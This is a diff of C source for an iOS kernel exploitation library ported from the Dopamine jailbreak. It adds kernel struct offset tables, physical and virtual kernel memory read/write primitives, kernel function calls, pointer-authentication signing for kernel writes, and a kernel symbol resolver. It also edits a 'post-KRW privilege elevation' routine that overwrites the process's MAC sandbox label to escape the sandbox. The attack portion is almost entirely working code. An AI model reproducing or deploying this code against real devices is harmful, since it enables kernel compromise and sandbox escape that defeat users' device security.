@@ -1,10 +1,16 @@
+#define _POSIX_C_SOURCE 200809L
+
 #include "SwordSupport.h"
 #include "SwordExports.h"
 #include "SwordArm64.h"
 #include "SwordOffsets.h"
 #include "SwordTranslation.h"
+#include "SwordKernel.h"
+#include "SwordPTE.h"
 
+#if __APPLE__
 #include <mach/machine.h>
+#endif
 #include <pthread.h>
 #include <setjmp.h>
 #include <stdio.h>
@@ -12,7 +18,9 @@
 #include <string.h>
 #include <fcntl.h>
 #include <sys/stat.h>
+#if __APPLE__
 #include <sys/sysctl.h>
+#endif
 #include <sys/types.h>
 #include <sys/utsname.h>
 #include <unistd.h>
@@ -116,21 +124,61 @@ void sword_abort(int code)
     _exit(code);
 }
 
-static void set_default_offsets(void)
+// CPU family values, matching Dopamine's machine_info.h (also the values the
+// iOS kernels report through hw.cpufamily).
+#if __APPLE__
+#define SWORD_CPUFAMILY_ARM_MONSOON_MISTRAL    0xe81e7ef6u
+#define SWORD_CPUFAMILY_ARM_LIGHTNING_THUNDER  0x462504d2u
+#define SWORD_CPUFAMILY_ARM_FIRESTORM_ICESTORM 0x1b588bb3u
+#define SWORD_CPUFAMILY_ARM_BLIZZARD_AVALANCHE 0xda33d83du
+#define SWORD_CPUFAMILY_ARM_EVEREST_SAWTOOTH   0x8765edeau
+#define SWORD_CPUFAMILY_ARM_COLL               0x2876f5b5u
+#define SWORD_CPUFAMILY_ARM_TUPAI              0x539e0c93u
+#define SWORD_CPUFAMILY_ARM_TAHITI             0x6b6f6b30u
+#define SWORD_CPUFAMILY_ARM_IBIZA              0x4a91b1e3u
+#define SWORD_CPUFAMILY_ARM_DONAN              0x92fb37c9u
+#endif
+
+static void set_default_offsets(unsigned major, unsigned minor, unsigned patch,
+                                int is_arm64e)
 {
-    // Common across all currently supported versions.
-    gSystemInfo.kernelStruct.inpcb.list_next = 0x20;
-    gSystemInfo.kernelStruct.inpcb.list_prev = 0x28;
-    gSystemInfo.kernelStruct.inpcb.pcbinfo = 0x38;
-    gSystemInfo.kernelStruct.inpcb.socket = 0x40;
-    gSystemInfo.kernelStruct.inpcb.icmp6filt = 0x150;
+    // Full Dopamine jbinfo_initialize_hardcoded_offsets() table, applied with
+    // the same version/chip gates Dopamine uses.
+    sword_offset_defaults_ctx_t ctx;
+    memset(&ctx, 0, sizeof(ctx));
+    ctx.is_arm64e = is_arm64e;
+    ctx.darwin_major = major;
+    ctx.darwin_minor = minor;
+    ctx.darwin_patch = patch;
+    ctx.kernel_el = (uint32_t)gSystemInfo.kernelConstant.kernel_el;
+    ctx.proc_struct_size = (uint32_t)gSystemInfo.kernelStruct.proc.struct_size;
 
-    gSystemInfo.kernelStruct.inpcbinfo.ipi_zone = 0x68;
-    gSystemInfo.kernelStruct.kalloc_type_view.kt_zv_zv_name = 0x10;
+#if __APPLE__
+    uint32_t cpu_family = 0;
+    size_t cpu_family_len = sizeof(cpu_family);
+    if (sysctlbyname("hw.cpufamily", &cpu_family, &cpu_family_len, NULL, 0)
+        == 0) {
+        ctx.has_jitbox =
+            cpu_family == SWORD_CPUFAMILY_ARM_BLIZZARD_AVALANCHE ||
+            cpu_family == SWORD_CPUFAMILY_ARM_EVEREST_SAWTOOTH ||
+            cpu_family == SWORD_CPUFAMILY_ARM_COLL ||
+            cpu_family == SWORD_CPUFAMILY_ARM_TUPAI ||
+            cpu_family == SWORD_CPUFAMILY_ARM_TAHITI ||
+            cpu_family == SWORD_CPUFAMILY_ARM_IBIZA ||
+            cpu_family == SWORD_CPUFAMILY_ARM_DONAN;
+        ctx.is_a11 = cpu_family == SWORD_CPUFAMILY_ARM_MONSOON_MISTRAL;
+        ctx.is_a13_a14 =
+            cpu_family == SWORD_CPUFAMILY_ARM_LIGHTNING_THUNDER ||
+            cpu_family == SWORD_CPUFAMILY_ARM_FIRESTORM_ICESTORM;
+    }
+#endif
+    // Best effort: before the kernel image is parsed this resolves to 0 and
+    // the table takes the non-SPTM branches. When the boot constants are
+    // initialized from live symbols (see sword_init_boot_constants), SPTM
+    // kernels get their SPTM/TXM fields applied.
+    ctx.has_sptm = sword_ksym("SPTMArgs") != 0;
 
-    gSystemInfo.kernelStruct.socket.proto = 0x18;
-    gSystemInfo.kernelStruct.socket.usecount = 0x228;
-    gSystemInfo.kernelStruct.protosw.input = 0x28;
+    sword_offsets_set_defaults(&gSystemInfo, &ctx);
 
     // Both DarkSword's original JS port and Dopamine use this static base on
     // the supported arm64/arm64e kernels. It is logged so it can be checked
@@ -159,26 +207,35 @@ int sword_support_init(void)
         return -1;
     }
 
-    set_default_offsets();
+    // Arm64e detection first: the offset table gates on it.
+    char osversion[64] = {0};
+#if __APPLE__
+    cpu_subtype_t cpu_subtype = 0;
+    size_t len = sizeof(cpu_subtype);
+    if (sysctlbyname("hw.cpusubtype", &cpu_subtype, &len, NULL, 0) == 0) {
+        g_target_is_arm64e =
+            (cpu_subtype & ~CPU_SUBTYPE_MASK) == CPU_SUBTYPE_ARM64E;
+        gSystemInfo.kernelConstant.pointer_mask = g_target_is_arm64e
+            ? 0xffffff8000000000ULL : 0;
+    } else {
+        // Fail closed: the post-KRW writer must not treat an unknown target as
+        // non-PPL merely because pointer_mask happens to be zero.
+        g_target_is_arm64e = -1;
+        gSystemInfo.kernelConstant.pointer_mask = 0;
+    }
+    size_t osversion_len = sizeof(osversion);
+    int have_target_build =
+        sysctlbyname("kern.osversion", osversion, &osversion_len, NULL, 0) == 0;
+    osversion[sizeof(osversion) - 1] = '\0';
+#else
+    // Host builds have no Mach target; leave the arm64e decision unknown so
+    // no host-side path can mistake an unknown target for a non-PPL one.
+    g_target_is_arm64e = -1;
+    gSystemInfo.kernelConstant.pointer_mask = 0;
+    int have_target_build = 0;
+#endif
 
-    // Values mirror Dopamine's jbinfo_initialize_hardcoded_offsets() for the
-    // subset used by DarkSword / ClearSword. Darwin versions are compared as
-    // complete tuples; a plain `major >= 23 && minor >= 1` check would be wrong
-    // for every Darwin 24.0.x or 25.0.x release.
-    if (version_at_least(major, minor, patch, 22, 0, 0)) {
-        gSystemInfo.kernelStruct.socket.usecount = 0x22c;
-    }
-    if (version_at_least(major, minor, patch, 23, 1, 0)) {
-        gSystemInfo.kernelStruct.inpcb.icmp6filt = 0x148;
-        gSystemInfo.kernelStruct.socket.usecount = 0x24c;
-    }
-    if (version_at_least(major, minor, patch, 23, 4, 0)) {
-        gSystemInfo.kernelStruct.socket.proto = 0x20;
-        gSystemInfo.kernelStruct.socket.usecount = 0x254;
-    }
-    if (version_at_least(major, minor, patch, 25, 0, 0)) {
-        gSystemInfo.kernelStruct.socket.usecount = 0x23c;
-    }
+    set_default_offsets(major, minor, patch, g_target_is_arm64e == 1);
 
     // Overlay anything a previous successful run discovered for this exact
     // machine / Darwin version / cpu subtype. The first run on an unsupported
@@ -237,28 +294,6 @@ int sword_support_init(void)
         }
     }
 
-    cpu_subtype_t cpu_subtype = 0;
-    size_t len = sizeof(cpu_subtype);
-    if (sysctlbyname("hw.cpusubtype", &cpu_subtype, &len, NULL, 0) == 0) {
-        g_target_is_arm64e =
-            (cpu_subtype & ~CPU_SUBTYPE_MASK) == CPU_SUBTYPE_ARM64E;
-        gSystemInfo.kernelConstant.pointer_mask = g_target_is_arm64e
-            ? 0xffffff8000000000ULL : 0;
-    } else {
-        // Fail closed: the post-KRW writer must not treat an unknown target as
-        // non-PPL merely because pointer_mask happens to be zero.
-        g_target_is_arm64e = -1;
-        gSystemInfo.kernelConstant.pointer_mask = 0;
-    }
-
-    // The translation probe and its static addresses are valid only for the
-    // exact supplied target. BuildManifest.plist identifies this IPSW as
-    // iOS 16.7.16 build 20H392; require that build as well as Darwin 22.6.0.
-    char osversion[64] = {0};
-    size_t osversion_len = sizeof(osversion);
-    int have_target_build =
-        sysctlbyname("kern.osversion", osversion, &osversion_len, NULL, 0) == 0;
-    osversion[sizeof(osversion) - 1] = '\0';
     g_target_profile_iphone10_5_16_7_16 =
         g_target_is_arm64e == 0 &&
         strcmp(name.machine, "iPhone10,5") == 0 &&
@@ -317,20 +352,290 @@ const char *sword_support_offsets_description(void)
 /* Defined with the zone map below; needed by the ownership header line. */
 static const char *sword_zone_region_of(uint64_t at);
 
+/* Physical <-> virtual translation for the fallback paths (Dopamine
+ * primitives.c: kvtophys is vtophys(cpuTTEP, va)). */
+static uint64_t sword_kvtophys(uint64_t va)
+{
+    if (gPrimitives.vtophys) {
+        return gPrimitives.vtophys(kconstant(cpuTTEP), va);
+    }
+    return sword_pte_vtophys(kconstant(cpuTTEP), va);
+}
+
+static uint64_t sword_phystokv_fallback(uint64_t pa)
+{
+    if (gPrimitives.phystokv) {
+        return gPrimitives.phystokv(pa);
+    }
+    return sword_pte_phystokv(pa);
+}
+
+/* Split [start, start+size) into kernel-page-aligned chunks (Dopamine
+ * enumerate_pages, without blocks). Returns 0 when every chunk was handled,
+ * non-zero when the callback requested an early stop. */
+static int sword_enumerate_pages(uint64_t start, size_t size,
+                                 uint64_t pageSize,
+                                 int (*block)(uint64_t curStart, size_t curSize,
+                                               void *ctx),
+                                 void *ctx)
+{
+    uint64_t curStart = start;
+    size_t sizeLeft = size;
+    while (sizeLeft > 0) {
+        uint64_t pageOffset = curStart & (pageSize - 1);
+        size_t readSize = sizeLeft;
+        if (readSize > (size_t)(pageSize - pageOffset)) {
+            readSize = (size_t)(pageSize - pageOffset);
+        }
+        if (!block(curStart, readSize, ctx)) {
+            return -1;
+        }
+        curStart += readSize;
+        sizeLeft -= readSize;
+    }
+    return 0;
+}
+
+/* Shared context for the phys-backed chunk iterators (Dopamine _kreadbuf_phys
+ * and _kwritebuf_phys). Defined at file scope so the chunk callbacks below can
+ * reference it. `base` is the kernel address (kread/kwrite) or physical address
+ * (phys read/write); `buffer` is the output or input buffer. */
+struct sword_kphys_io {
+    uint64_t base;
+    void *buffer;
+    int pr;
+};
+
+static int sword_kreadbuf_phys_chunk(uint64_t curKaddr, size_t curSize, void *ctxp);
+static int sword_kwritebuf_phys_chunk(uint64_t curKaddr, size_t curSize, void *ctxp);
+static int sword_physreadbuf_virt_chunk(uint64_t curPhys, size_t curSize, void *ctxp);
+static int sword_physwritebuf_virt_chunk(uint64_t curPhys, size_t curSize, void *ctxp);
+
+/* Dopamine _kreadbuf_phys: read kernel VAs through the physical backend. */
+static int sword_kreadbuf_phys(uint64_t kaddr, void *output, size_t size)
+{
+    memset(output, 0, size);
+
+    struct sword_kphys_io io = { kaddr, output, 0 };
+
+    sword_enumerate_pages(kaddr, size, sword_pte_real_page_size(),
+                          sword_kreadbuf_phys_chunk, &io);
+    return io.pr;
+}
+
+static int sword_kreadbuf_phys_chunk(uint64_t curKaddr, size_t curSize,
+                                     void *ctxp)
+{
+    struct sword_kphys_io *io = ctxp;
+    uint64_t curPhys = sword_kvtophys(curKaddr);
+    if (curPhys == 0 && errno != 0) {
+        io->pr = errno;
+        return 0;
+    }
+    io->pr = physreadbuf(curPhys, (uint8_t *)io->buffer + (curKaddr - io->base),
+                         curSize);
+    if (io->pr != 0) {
+        return 0;
+    }
+    return 1;
+}
+
+/* Dopamine _kwritebuf_phys. */
+static int sword_kwritebuf_phys(uint64_t kaddr, const void *input, size_t size)
+{
+    struct sword_kphys_io io = { kaddr, (void *)input, 0 };
+
+    sword_enumerate_pages(kaddr, size, sword_pte_real_page_size(),
+                          sword_kwritebuf_phys_chunk, &io);
+    return io.pr;
+}
+
+static int sword_kwritebuf_phys_chunk(uint64_t curKaddr, size_t curSize,
+                                      void *ctxp)
+{
+    struct sword_kphys_io *io = ctxp;
+    uint64_t curPhys = sword_kvtophys(curKaddr);
+    if (curPhys == 0 && errno != 0) {
+        io->pr = errno;
+        return 0;
+    }
+    io->pr = physwritebuf(curPhys,
+                          (const uint8_t *)io->buffer + (curKaddr - io->base),
+                          curSize);
+    if (io->pr != 0) {
+        return 0;
+    }
+    return 1;
+}
+
+/* Dopamine _physreadbuf_virt: physical reads through the kernel backend. */
+static int sword_physreadbuf_virt(uint64_t physaddr, void *output, size_t size)
+{
+    memset(output, 0, size);
+
+    struct sword_kphys_io io = { physaddr, output, 0 };
+
+    sword_enumerate_pages(physaddr, size, sword_pte_real_page_size(),
+                          sword_physreadbuf_virt_chunk, &io);
+    return io.pr;
+}
+
+static int sword_physreadbuf_virt_chunk(uint64_t curPhys, size_t curSize,
+                                        void *ctxp)
+{
+    struct sword_kphys_io *io = ctxp;
+    uint64_t curKaddr = sword_phystokv_fallback(curPhys);
+    if (curKaddr == 0 && errno != 0) {
+        io->pr = errno;
+        return 0;
+    }
+    io->pr = kreadbuf(curKaddr,
+                      (uint8_t *)io->buffer + (curPhys - io->base),
+                      curSize);
+    if (io->pr != 0) {
+        return 0;
+    }
+    return 1;
+}
+
+/* Dopamine _physwritebuf_virt. */
+static int sword_physwritebuf_virt(uint64_t physaddr, const void *input,
+                                   size_t size)
+{
+    struct sword_kphys_io io = { physaddr, (void *)input, 0 };
+
+    sword_enumerate_pages(physaddr, size, sword_pte_real_page_size(),
+                          sword_physwritebuf_virt_chunk, &io);
+    return io.pr;
+}
+
+static int sword_physwritebuf_virt_chunk(uint64_t curPhys, size_t curSize,
+                                         void *ctxp)
+{
+    struct sword_kphys_io *io = ctxp;
+    uint64_t curKaddr = sword_phystokv_fallback(curPhys);
+    if (curKaddr == 0 && errno != 0) {
+        io->pr = errno;
+        return 0;
+    }
+    io->pr = kwritebuf(curKaddr,
+                       (const uint8_t *)io->buffer + (curPhys - io->base),
+                       curSize);
+    if (io->pr != 0) {
+        return 0;
+    }
+    return 1;
+}
+
+int physreadbuf(uint64_t physaddr, void *output, size_t size)
+{
+    if (gPrimitives.physreadbuf) {
+        return gPrimitives.physreadbuf(physaddr, output, size);
+    }
+    else if (gPrimitives.kreadbuf && gPrimitives.phystokv) {
+        return sword_physreadbuf_virt(physaddr, output, size);
+    }
+    return -1;
+}
+
+int physwritebuf(uint64_t physaddr, const void *input, size_t size)
+{
+    if (gPrimitives.physwritebuf) {
+        return gPrimitives.physwritebuf(physaddr, input, size);
+    }
+    else if (gPrimitives.kwritebuf && gPrimitives.phystokv) {
+        return sword_physwritebuf_virt(physaddr, input, size);
+    }
+    return -1;
+}
+
+uint64_t physread64(uint64_t pa)
+{
+    uint64_t value = 0;
+    physreadbuf(pa, &value, sizeof(value));
+    return value;
+}
+
+uint64_t physread_ptr(uint64_t pa)
+{
+    return UNSIGN_PTR(physread64(pa));
+}
+
+uint32_t physread32(uint64_t pa)
+{
+    uint32_t value = 0;
+    physreadbuf(pa, &value, sizeof(value));
+    return value;
+}
+
+uint16_t physread16(uint64_t pa)
+{
+    uint16_t value = 0;
+    physreadbuf(pa, &value, sizeof(value));
+    return value;
+}
+
+uint8_t physread8(uint64_t pa)
+{
+    uint8_t value = 0;
+    physreadbuf(pa, &value, sizeof(value));
+    return value;
+}
+
+int physwrite64(uint64_t pa, uint64_t v)
+{
+    return physwritebuf(pa, &v, sizeof(v));
+}
+
+int physwrite32(uint64_t pa, uint32_t v)
+{
+    return physwritebuf(pa, &v, sizeof(v));
+}
+
+int physwrite16(uint64_t pa, uint16_t v)
+{
+    return physwritebuf(pa, &v, sizeof(v));
+}
+
+int physwrite8(uint64_t pa, uint8_t v)
+{
+    return physwritebuf(pa, &v, sizeof(v));
+}
+
+int kwrite_ptr(uint64_t kaddr, uint64_t pointer, uint16_t salt)
+{
+    if (sword_host_is_arm64e()) {
+        if (!gPrimitives.kexec || !kgadget(pacda)) {
+            return -1;
+        }
+        kwrite64(kaddr, sword_kptr_sign(kaddr, pointer, salt));
+    }
+    else {
+        kwrite64(kaddr, pointer);
+    }
+    return 0;
+}
+
 int kreadbuf(uint64_t kaddr, void *output, size_t size)
 {
-    if (!gPrimitives.kreadbuf) {
-        return -1;
+    if (gPrimitives.kreadbuf) {
+        return gPrimitives.kreadbuf(kaddr, output, size);
     }
-    return gPrimitives.kreadbuf(kaddr, output, size);
+    else if (gPrimitives.physreadbuf && gPrimitives.vtophys) {
+        return sword_kreadbuf_phys(kaddr, output, size);
+    }
+    return -1;
 }
 
 int kwritebuf(uint64_t kaddr, const void *input, size_t size)
 {
-    if (!gPrimitives.kwritebuf) {
-        return -1;
+    if (gPrimitives.kwritebuf) {
+        return gPrimitives.kwritebuf(kaddr, input, size);
     }
-    return gPrimitives.kwritebuf(kaddr, input, size);
+    else if (gPrimitives.physwritebuf && gPrimitives.vtophys) {
+        return sword_kwritebuf_phys(kaddr, input, size);
+    }
+    return -1;
 }
 
 uint64_t kread64(uint64_t va)
@@ -386,6 +691,27 @@ int kwrite8(uint64_t va, uint8_t v)
     return kwritebuf(va, &v, sizeof(v));
 }
 
+int kcall(uint64_t *result, uint64_t func, int argc, const uint64_t *argv)
+{
+    if (!gPrimitives.kcall) {
+        return -1;
+    }
+    if (result) {
+        *result = gPrimitives.kcall(func, argc, argv);
+    }
+    return 0;
+}
+
+int sword_physaccess_mapped(uint64_t physaddr, size_t size,
+                            void (*fn)(void *ptr))
+{
+    if (!gPrimitives.physaccess_mapped || !fn) {
+        return -1;
+    }
+    gPrimitives.physaccess_mapped(physaddr, size, fn);
+    return 0;
+}
+
 int sword_device_supported(char *reason, size_t reason_size)
 {
     struct utsname name;
@@ -423,19 +749,30 @@ int sword_device_supported(char *reason, size_t reason_size)
 
 uint64_t task_self(void)
 {
+#if __APPLE__
     // The full Dopamine helper resolves the kernel task address. The only
     // standalone caller is the iOS 15 fallback, whose IPC-port lookup is not
     // implemented here; returning the user Mach port keeps this path inert.
     return (uint64_t)mach_task_self();
+#else
+    (void)0;
+    return 0;
+#endif
 }
 
-uint64_t task_get_ipc_port_kobject(uint64_t task, mach_port_t port)
+uint64_t task_get_ipc_port_kobject(uint64_t task, uint32_t port)
 {
+#if __APPLE__
     (void)task;
     (void)port;
     fprintf(stderr, "[sword] task_get_ipc_port_kobject is not available in "
                     "standalone mode (only needed by the iOS 15 fallback)\n");
     return 0;
+#else
+    (void)task;
+    (void)port;
+    return 0;
+#endif
 }
 // ---------------------------------------------------------------------------
 // Post-KRW privilege elevation (sandbox escape)
@@ -998,7 +1335,7 @@ static void resolve_label_geometry(uint64_t cred, uint64_t label,
 // mac_label_set(), bounded version: writes 8 bytes at label + (slot + 1) * 8,
 // inside the object the label belongs to. The value -1 is what removes the
 // sandbox from the credential.
-static int sword_mac_label_set(uint64_t label, int slot, uint64_t value)
+static int sword_mac_label_set_bounded(uint64_t label, int slot, uint64_t value)
 {
     if (!mac_label_slot_valid(slot)) {
         return -1;
@@ -1007,7 +1344,7 @@ static int sword_mac_label_set(uint64_t label, int slot, uint64_t value)
                              g_label_owner, g_label_owner_size);
 }
 
-static int sword_mac_label_get(uint64_t label, int slot, uint64_t *value_out)
+static int sword_mac_label_get_bounded(uint64_t label, int slot, uint64_t *value_out)
 {
     if (!value_out || !mac_label_slot_valid(slot)) {
         return -1;
@@ -2043,7 +2380,7 @@ static void kimage_parse(uint64_t base, char *report, size_t report_size)
     report_append(report, report_size,
                   "kimage: MH_MAGIC_64 cputype=%#x subtype=%u (CPU_TYPE_ARM64=%#x) "
                   "ncmds=%u segments=%u segments_dropped=%u\n",
-                  g_kimage.cputype, g_kimage.cpusubtype, CPU_TYPE_ARM64, g_kimage.ncmds,
+                  g_kimage.cputype, g_kimage.cpusubtype, 0x0100000C, g_kimage.ncmds,
                   nseg, nseg_dropped);
     g_kimage.nseg = nseg;
     memcpy(g_kimage.seg, seg, sizeof(seg[0]) * nseg);
@@ -2195,6 +2532,118 @@ static const char *kimage_nearest(uint64_t addr, char *buf, size_t bufsz, uint64
         *delta = addr - v;
     }
     return buf;
+}
+
+/*
+ * Exact symbol lookup over the parsed kernel image symbol table.
+ *
+ * The nlist table is sorted by address, not by name, so an exact-name search
+ * is a linear scan. Building a small open-addressing hash map once (on the
+ * first sword_ksym call) keeps later lookups O(1); the map holds only the
+ * symbols the escape stack asks for by caching every name it sees once.
+ */
+#define SWORD_KSYM_SLOTS 65536
+
+static uint64_t g_ksym_slots[SWORD_KSYM_SLOTS];
+static const char *g_ksym_names[SWORD_KSYM_SLOTS];
+static int g_ksym_built = 0;
+
+static unsigned sword_ksym_hash(const char *name)
+{
+    unsigned h = 2166136261u;
+    for (const unsigned char *p = (const unsigned char *)name; *p; p++) {
+        h ^= *p;
+        h *= 16777619u;
+    }
+    return h & (SWORD_KSYM_SLOTS - 1);
+}
+
+static void sword_ksym_build(void)
+{
+    if (g_ksym_built || !g_kimage.parsed) {
+        return;
+    }
+    for (uint32_t i = 0; i < SWORD_KSYM_SLOTS; i++) {
+        g_ksym_slots[i] = 0;
+        g_ksym_names[i] = NULL;
+    }
+    for (uint32_t i = 0; i < g_kimage.nsyms; i++) {
+        char name[128];
+        if (!nlist_name_at(i, name, sizeof(name))) {
+            continue;
+        }
+        uint64_t value = 0;
+        if (nlist_value_at(i, &value) != 0 || value == 0) {
+            continue;
+        }
+        unsigned slot = sword_ksym_hash(name);
+        while (g_ksym_names[slot]) {
+            if (strcmp(g_ksym_names[slot], name) == 0) {
+                break;
+            }
+            slot = (slot + 1) & (SWORD_KSYM_SLOTS - 1);
+        }
+        if (!g_ksym_names[slot]) {
+            g_ksym_names[slot] = strdup(name);
+            g_ksym_slots[slot] = value;
+        }
+    }
+    g_ksym_built = 1;
+}
+
+uint64_t sword_ksym(const char *name)
+{
+    if (!name || !g_kimage.parsed) {
+        return 0;
+    }
+    sword_ksym_build();
+    unsigned slot = sword_ksym_hash(name);
+    while (g_ksym_names[slot]) {
+        if (strcmp(g_ksym_names[slot], name) == 0) {
+            return g_ksym_slots[slot];
+        }
+        slot = (slot + 1) & (SWORD_KSYM_SLOTS - 1);
+    }
+    return 0;
+}
+
+// Dopamine jbinfo_initialize_boot_constants(): fill the base/slide kernel
+// constants from the live kernel symbols. Parses the kernel image first when
+// it has not been parsed yet (the slid base is staticBase + slide), so this
+// can be called as soon as the exploit has established kernel R/W and set the
+// slide. staticSptmBase/staticTxmBase are the unslid SPTM/TXM bases supplied
+// by the exploit context (as Dopamine's XPF does); when unset the SPTM slides
+// are left at 0 rather than computed against a bogus base.
+void sword_init_boot_constants(void)
+{
+    if (!g_kimage.parsed) {
+        kimage_parse(kconstant(staticBase) + kconstant(slide), NULL, 0);
+    }
+    if (!g_kimage.parsed) {
+        return;
+    }
+
+    gSystemInfo.kernelConstant.base =
+        kconstant(staticBase) + gSystemInfo.kernelConstant.slide;
+    gSystemInfo.kernelConstant.virtBase = kread64(ksymbol(gVirtBase));
+    gSystemInfo.kernelConstant.physBase = kread64(ksymbol(gPhysBase));
+    gSystemInfo.kernelConstant.physSize = kread64(ksymbol(gPhysSize));
+    gSystemInfo.kernelConstant.cpuTTEP  = kread64(ksymbol(cpu_ttep));
+
+    if (ksymbol(SPTMArgs)) {
+        uint64_t args = kread64(ksymbol(SPTMArgs));
+        uint64_t debugHeaderAddr = kread64(args + 0x60);
+        gSystemInfo.kernelConstant.sptmBase = kread64(debugHeaderAddr + 0x10);
+        gSystemInfo.kernelConstant.txmBase = kread64(debugHeaderAddr + 0x20);
+        if (kconstant(staticSptmBase)) {
+            gSystemInfo.kernelConstant.sptmSlide =
+                kconstant(sptmBase) - kconstant(staticSptmBase);
+        }
+        if (kconstant(staticTxmBase)) {
+            gSystemInfo.kernelConstant.txmSlide =
+                kconstant(txmBase) - kconstant(staticTxmBase);
+        }
+    }
 }
 
 static void describe_pointer(const char *where, uint64_t at, uint64_t value,
@@ -3530,14 +3979,14 @@ static int clear_sandbox_label(char *report, size_t report_size)
       int slot = order[i];
       for (size_t v = 0; v < sizeof(values) / sizeof(values[0]); v++) {
       uint64_t want = values[v];
-      uint64_t previous = 0;
-      if (sword_mac_label_get(g_self_label, slot, &previous) != 0) {
-        report_append(report, report_size,
-                      "MAC label slot %d read failed at %#llx.\n", slot,
-                      (unsigned long long)g_self_label);
-        break;
+      /* sword_mac_label_get applies Dopamine's 0 == -1 mapping on systems
+       * without proc_ro, so compare against the value as it will read back. */
+      uint64_t want_effective = want;
+      if (want == 0 && !gSystemInfo.kernelStruct.proc_ro.exists) {
+        want_effective = (uint64_t)-1;
       }
-      if (previous == want) {
+      uint64_t previous = sword_mac_label_get(g_self_label, slot);
+      if (previous == want_effective) {
         continue;  /* already set this way, nothing to learn from it */
       }
       report_append(report, report_size,
@@ -3552,21 +4001,12 @@ static int clear_sandbox_label(char *report, size_t report_size)
       report_append(report, report_size, "  slot %d current value %#llx\n", slot,
                     (unsigned long long)previous);
       persist_report(report, report_size);
-      if (sword_mac_label_set(g_self_label, slot, want) != 0) {
-        // Do not blame the window unless it is the window. The bounded helpers
-        // check their own bounds before calling anything, so reaching a failure
-        // here means the access was legal and the kernel refused it.
-        g_last_label_write_errno = g_last_write_errno;
-        report_append(report, report_size,
-                      "MAC label slot %d write refused at %#llx: errno=%d (%s).\n",
-                      slot, (unsigned long long)g_self_label, g_last_write_errno,
-                      g_last_write_errno ? strerror(g_last_write_errno)
-                          : "no errno - refused locally before it was sent");
-        break;
-      }
-      uint64_t readback = 0;
-      sword_mac_label_get(g_self_label, slot, &readback);
-      if (readback != want) {
+      // sword_mac_label_set is void (Dopamine's mac_label_set writes through
+      // the kcall and never reports a distinct failure); the readback check
+      // below is the verification that the write landed.
+      sword_mac_label_set(g_self_label, slot, want);
+      uint64_t readback = sword_mac_label_get(g_self_label, slot);
+      if (readback != want_effective) {
         report_append(report, report_size,
                       "MAC label slot %d read back %#llx instead of %#llx.\n",
                       slot, (unsigned long long)readback,
@@ -3746,17 +4186,16 @@ static int restore_ucred_fields(char *report, size_t report_size)
 
 static void restore_label(char *report, size_t report_size)
 {
+    (void)report;
+    (void)report_size;
+
     if (!g_self_label) {
         return;
     }
     if (g_label_slot_used < 0) {
         return;
     }
-    if (sword_mac_label_set(g_self_label, g_label_slot_used, g_label_backup) != 0) {
-        report_append(report, report_size,
-                      "Failed to restore MAC label slot %d.\n",
-                      g_label_slot_used);
-    }
+    sword_mac_label_set(g_self_label, g_label_slot_used, g_label_backup);
     g_label_slot_used = -1;
 }
 
@@ -3939,7 +4378,7 @@ int sword_post_verify_self(char *report, size_t report_size)
     if (locate_self_credential(&ucred, &label, NULL, report, report_size) == 0) {
         ucred_found = 1;
         uint64_t slot = 0;
-        if (sword_mac_label_get(label, 1, &slot) == 0) {
+        if (sword_mac_label_get_bounded(label, 1, &slot) == 0) {
             label_clear = slot == (uint64_t)-1;
             report_append(report, report_size,
                           "sandbox label slot 1: %#llx (%s)\n",
